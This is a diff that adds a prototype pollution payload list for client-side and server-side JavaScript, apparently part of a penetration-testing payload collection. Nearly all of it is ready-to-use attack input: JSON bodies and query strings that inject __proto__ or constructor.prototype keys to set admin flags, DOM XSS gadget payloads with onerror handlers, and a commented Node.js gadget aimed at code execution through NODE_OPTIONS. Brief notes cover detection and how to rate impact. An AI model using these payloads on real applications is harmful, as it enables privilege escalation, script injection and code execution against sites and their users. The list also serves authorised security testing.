@@ -1,0 +1,35 @@
+# Prototype Pollution Payloads (client-side & server-side JS)
+# Pollute Object.prototype via __proto__ / constructor.prototype, then reach a
+# gadget: XSS (client), RCE/DoS/auth-bypass (server Node).
+
+# ── JSON body (server-side: merge / Object.assign / lodash _.merge) ──────────
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"polluted":"yes"}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+{"__proto__":{"role":"admin"}}
+# Nested
+{"a":{"__proto__":{"polluted":"yes"}}}
+
+# ── Query string / URL params (client-side) ───────────────────────────────────
+?__proto__[polluted]=yes
+?__proto__.polluted=yes
+?constructor[prototype][polluted]=yes
+?a[__proto__][polluted]=yes
+?__proto__[isAdmin]=true
+
+# ── Detection (console / reflected) ───────────────────────────────────────────
+# After sending the payload, check:  Object.prototype.polluted  === "yes"
+# Server-side blind: pollute a value the app later reads (e.g. {"__proto__":{"status":500}})
+# and observe behaviour change.
+
+# ── Known client gadgets → DOM XSS ────────────────────────────────────────────
+# jQuery $.extend, Lodash merge/set, sanitizer configs. Example gadget:
+{"__proto__":{"src":"data:,alert(1)"}}
+{"__proto__":{"innerHTML":"<img src=x onerror=alert(document.domain)>"}}
+
+# ── Server-side Node gadgets → RCE (library-specific) ─────────────────────────
+# child_process spawn env/shell, ejs/pug template options, require() resolution.
+# {"__proto__":{"shell":"/proc/self/exe","argv0":"node","NODE_OPTIONS":"--require /proc/self/environ"}}
+
+# Impact: alert(1) alone is weak. Prove a concrete gadget (auth bypass flag read
+# by the app, or XSS execution, or OOB/RCE). Pollution without a reached sink = Low.
